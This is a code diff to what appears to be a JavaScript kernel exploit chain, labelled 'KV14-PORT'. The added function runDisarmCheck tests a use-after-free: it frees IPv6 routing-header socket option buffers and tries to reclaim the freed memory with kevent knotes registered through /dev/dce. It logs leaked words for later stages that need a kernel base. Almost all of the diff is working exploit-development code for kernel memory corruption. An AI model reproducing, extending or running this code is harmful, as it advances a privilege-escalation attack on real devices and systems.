@@ -174,14 +174,16 @@ function scn64(name, a, b, c, d, e, f) {
 }
 
 // ---------- stage-2 primitives (bytecode-exact) ----------
-function buildTemplate() {
+function buildTemplate(markLo, markHi) {
+  const lo = markLo === undefined ? TPL_LO : (markLo >>> 0);
+  const hi = markHi === undefined ? TPL_HI : (markHi >>> 0);
   const tpl = allocBuf(512);
   zeroBuf(tpl);
   tpl.dv.setUint8(1, 30);          // ip6r_len: (30+1)*8 = 248
   tpl.dv.setUint8(3, 15);          // ip6r_segleft = 15
   for (let off = 8; off + 8 <= RTH_LEN; off += 8) {
-    tpl.dv.setUint32(off, TPL_LO, true);
-    tpl.dv.setUint32(off + 4, TPL_HI, true);
+    tpl.dv.setUint32(off, lo, true);
+    tpl.dv.setUint32(off + 4, hi, true);
   }
   return tpl;
 }
@@ -1528,8 +1530,7 @@ export async function runFilterSweep(c) {
    it proves whether /dev/dce accepts filter -18 on this firmware before
    spending the full 32-try scan. No kernel base is required; kbase only
    enters at stage4. A clean EINVAL here closes the Hx1400 lane. */
-export async function runLeakProbe(c) {
-  STATE.ctx = c;
+export async function runLeakProbe(c) {  STATE.ctx = c;
   log("KV14-PORT", "stage2 one-plant dce/kevent probe kbase=not-needed");
   try {
     ensureStubs();
@@ -1557,6 +1558,169 @@ export async function runLeakProbe(c) {
       " target=" + res.target + " targetFd=" + res.targetFd +
       " cand=" + res.cand + " round=" + res.round);
     return res;
+  } catch (e) {
+    log("KV14-FAIL", e && e.message ? e.message : String(e));
+    throw e;
+  }
+}
+
+/* Free/reclaim check. The sweep planted 7 filters x 10 victims and not one
+   victim changed, which means the freed RTHDR buffer was never reclaimed by
+   a knote. Two candidate causes, separated here in one cheap run:
+
+   A) setsockopt(IPV6_RTHDR, NULL, 0) does not actually free the stored
+      buffer on 14.04, so there is never a hole to reclaim.
+   B) the free happens, but struct knote lives in a different malloc bucket
+      than the 248-byte RTHDR copy, so the knote never lands in the hole.
+
+   Stage A arms a socket, disarms it, and re-reads it: if +8/+12 still hold
+   the template, the option survived the NULL setsockopt. Stage B (only when
+   A shows a real free) plants one knote per accepted filter and re-reads the
+   same slot, reporting the first non-template word anywhere in the buffer.
+   No victims beyond four fds, no kernel write. */
+export async function runDisarmCheck(c) {
+  STATE.ctx = c;
+  log("KV14-PORT", "RTHDR free/reclaim check (4 fds, no spray)");
+  try {
+    ensureStubs();
+    const tpl = buildTemplate();
+    const fds = [];
+    for (let i = 0; i < 4; i++) {
+      const fd = scn("socket", AF_INET6, SOCK_DGRAM, 0);
+      if (fd > 0) fds.push(fd);
+    }
+    if (fds.length < 2) fin("socket n=" + fds.length);
+    log("SPRAY", "sockets=" + fds.length);
+    let armed = 0;
+    for (const fd of fds) if (rearm(fd, tpl) === 0) armed++;
+    log("ARMS", "armed=" + armed + "/" + fds.length + " size=" + RTH_LEN);
+    if (armed !== fds.length) fin("template arm " + armed + "/" + fds.length +
+      " errno=" + errnoOf());
+
+    const rdb = allocBuf(512);
+    const rdb32 = new Uint32Array(rdb.ab);
+    const lenp = allocBuf(8);
+    const read = function (fd) {
+      zeroBuf(rdb);
+      lenp.dv.setUint32(0, RTH_LEN, true);
+      lenp.dv.setUint32(4, 0, true);
+      const rc = scn("getsockopt", fd, IPPROTO_IPV6, IPV6_RTHDR,
+        rdb.addr, lenp.addr, 0);
+      const er = rc !== 0 ? errnoOf() : 0;
+      return {
+        rc, er,
+        len: lenp.dv.getUint32(0, true) >>> 0,
+        w8: rdb32[2] >>> 0, w12: rdb32[3] >>> 0,
+      };
+    };
+    const fmt = function (tag, fd, r) {
+      log(tag, "fd=" + fd + " rc=" + r.rc + " len=" + r.len +
+        " w8=0x" + r.w8.toString(16) + " w12=0x" + r.w12.toString(16) +
+        (r.rc !== 0 ? " errno=" + r.er : ""));
+    };
+
+    const victim = fds[0];
+    fmt("KV-FREE-BEFORE", victim, read(victim));
+
+    /* Three plausible "free" spellings, in order; after each, re-read. */
+    const ways = [
+      ["null0", function () { return disarm(victim); }],
+      ["ptr0", function () {
+        return scn("setsockopt", victim, IPPROTO_IPV6, IPV6_RTHDR,
+          tpl.addr, 0, 0);
+      }],
+      ["hdr0", function () {
+        const z = allocBuf(32); zeroBuf(z);
+        return scn("setsockopt", victim, IPPROTO_IPV6, IPV6_RTHDR,
+          z.addr, 4, 0);
+      }],
+    ];
+    let freedBy = "none";
+    for (const w of ways) {
+      const rc = w[1]();
+      const r = read(victim);
+      log("KV-FREE-TRY", w[0] + " rc=" + rc +
+        (rc !== 0 ? " errno=" + errnoOf() : "") +
+        " after: rc=" + r.rc + " len=" + r.len +
+        " w8=0x" + r.w8.toString(16) + " w12=0x" + r.w12.toString(16));
+      if (r.rc === 0 && r.len === RTH_LEN &&
+          r.w8 === TPL_LO && r.w12 === TPL_HI) {
+        continue;                     // still the same live option; next spelling
+      }
+      if (r.rc !== 0 || r.len === 0 || (r.w8 === 0 && r.w12 === 0)) {
+        freedBy = w[0];               // slot is empty: a real free
+        break;
+      }
+      freedBy = w[0] + "(resized)";   // option replaced, not a hole we can read
+      break;
+    }
+    log("KV-FREE-VERDICT", "spelling=" + freedBy);
+    if (freedBy !== "null0" && freedBy !== "ptr0") {
+      log("KV-FREE-NONE", "no readable free spelling; sweep cannot reclaim");
+      return { freedBy, planted: 0, hit: -1, reuse: "n/a" };
+    }
+
+    /* A2: does a same-size RTHDR on another socket reuse the hole? This
+       separates "allocator never reuses the hole" from "knote is the wrong
+       bucket". */
+    const mark = buildTemplate(0xa1a1a1a1, 0xb2b2b2b2);
+    const refill = rearm(fds[1], mark);
+    const r2 = read(victim);
+    const reuse = r2.rc === 0 && r2.w8 === 0xa1a1a1a1 && r2.w12 === 0xb2b2b2b2
+      ? "yes" : "no";
+    log("KV-FREE-REUSE", "refillFd=" + fds[1] + " rc=" + refill +
+      " victim w8=0x" + r2.w8.toString(16) +
+      " w12=0x" + r2.w12.toString(16) + " reuse=" + reuse);
+
+    /* Re-arm, then repeat: free the slot and immediately plant knotes on it. */
+    if (rearm(victim, tpl) !== 0) fin("re-arm rc=" + errnoOf());
+    const cands = [ -17, -19, -16, -20, -21, -22, -23 ];
+    const dev = allocBuf(32); zeroBuf(dev);
+    for (let i = 0; i < DEV_DCE.length; i++)
+      dev.dv.setUint8(i, DEV_DCE.charCodeAt(i));
+    const cl = allocBuf(64);
+    let planted = 0, hit = -1;
+    for (const f of cands) {
+      /* free the armed slot, then let one kevent register consume it */
+      if (freedBy === "null0") disarm(victim);
+      else if (freedBy === "ptr0")
+        scn("setsockopt", victim, IPPROTO_IPV6, IPV6_RTHDR, tpl.addr, 0, 0);
+      const dce = scn("open", dev.addr, 2, 0, 0, 0, 0);
+      const kq = scn("kqueue");
+      if (dce < 0 || kq < 0) {
+        log("KV-FREE-ABORT", "open=" + dce + " kq=" + kq +
+          " errno=" + errnoOf());
+        break;
+      }
+      zeroBuf(cl);
+      cl.dv.setUint32(0, dce >>> 0, true);
+      cl.dv.setInt16(8, f, true);
+      cl.dv.setInt16(10, 1, true);
+      cl.dv.setUint32(16, 90, true);
+      const rc = scn("kevent", kq, cl.addr, 1, 0, 0, 0);
+      planted++;
+      const r = read(victim);
+      // report any word that is neither template nor zero, plus +8/+12
+      let weird = 0, woff = -1;
+      for (let w = 2; w < (RTH_LEN >> 2); w++) {
+        const v = rdb32[w] >>> 0;
+        if (v === TPL_LO || v === TPL_HI || v === 0) continue;
+        weird++; if (woff < 0) woff = w << 2;
+      }
+      log("KV-FREE-PLANT", "filter=" + f + " dce=" + dce + " kevent rc=" + rc +
+        (rc !== 0 ? " errno=" + errnoOf() : "") +
+        " after: rc=" + r.rc + " len=" + r.len +
+        " w8=0x" + r.w8.toString(16) + " w12=0x" + r.w12.toString(16) +
+        " weird=" + weird + (woff >= 0 ? " at=" + woff : ""));
+      if (weird > 0 || r.len !== RTH_LEN) { hit = f; break; }
+      if (rearm(victim, tpl) !== 0) {
+        log("KV-FREE-REARM", "failed errno=" + errnoOf());
+        break;
+      }
+      await tick();
+    }
+    log("KV-FREE-DONE", "planted=" + planted + " hit=" + hit);
+    return { freedBy, planted, hit, reuse };
   } catch (e) {
     log("KV14-FAIL", e && e.message ? e.message : String(e));
     throw e;
